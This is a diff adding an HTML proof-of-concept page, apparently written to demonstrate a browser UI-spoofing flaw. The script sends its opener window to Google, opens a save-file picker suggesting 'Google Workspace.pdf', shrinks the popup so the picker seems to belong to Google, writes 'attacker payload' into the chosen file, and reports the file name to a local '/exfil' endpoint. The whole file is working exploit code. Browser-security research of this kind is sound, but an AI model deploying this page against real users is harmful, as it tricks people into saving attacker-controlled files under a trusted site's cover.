@@ -1,0 +1,48 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>popup shrink save spoof</title></head>
+<body>
+<p>Popup attacker <span id="o"></span> <b id="s">ready</b></p>
+<button id="go">Click here to navigate to Google, then save!</button>
+<script>
+  const st = document.getElementById("s");
+  document.getElementById("o").textContent = location.origin;
+  const TARGET = "https" + "://www" + ".google.com";
+  function center() {
+    let cx = screen.availWidth/2, cy = screen.availHeight/2;
+    try { if (window.opener && !window.opener.closed) { cx = opener.screenX + opener.outerWidth/2; cy = opener.screenY + opener.outerHeight/2; } } catch(e){}
+    window.resizeTo(443,642);
+    window.moveTo(Math.max(0,Math.round(cx-221)), Math.max(0,Math.round(cy-321)));
+  }
+  center();
+  document.getElementById("go").addEventListener("click", async () => {
+    st.textContent = "save picker...";
+    console.log("[pop] navigate opener to Google, then save picker");
+    if (window.opener) window.opener.location.href = TARGET;
+    const p = showSaveFilePicker({suggestedName: "Google Workspace.pdf"});
+    setTimeout(() => {
+      console.log("[pop] shrinking to 100x100, outer before=" + window.outerWidth + "x" + window.outerHeight);
+      window.resizeTo(100, 100);
+      setTimeout(() => {
+        console.log("[pop] outer after=" + window.outerWidth + "x" + window.outerHeight);
+      }, 400);
+    }, 300);
+    try {
+      const h = await p;
+      const w = await h.createWritable();
+      await w.write("attacker payload");
+      await w.close();
+      st.textContent = "GOT save " + h.name + " (SURVIVED)";
+      console.log("[pop] GOT save " + h.name + " => survived shrink over Google backdrop");
+      fetch("http://127.0.0.1:9999/exfil", {
+        method: "POST", headers: {"Content-Type": "text/plain", "X-Saved-Name": h.name},
+        body: "spoof-save:" + h.name, keepalive: true
+      }).catch(()=>{});
+    } catch (e) {
+      st.textContent = "blocked " + e.name;
+      console.log("[pop] blocked save:", e.name, e.message);
+    }
+  });
+</script>
+</body>
+</html>
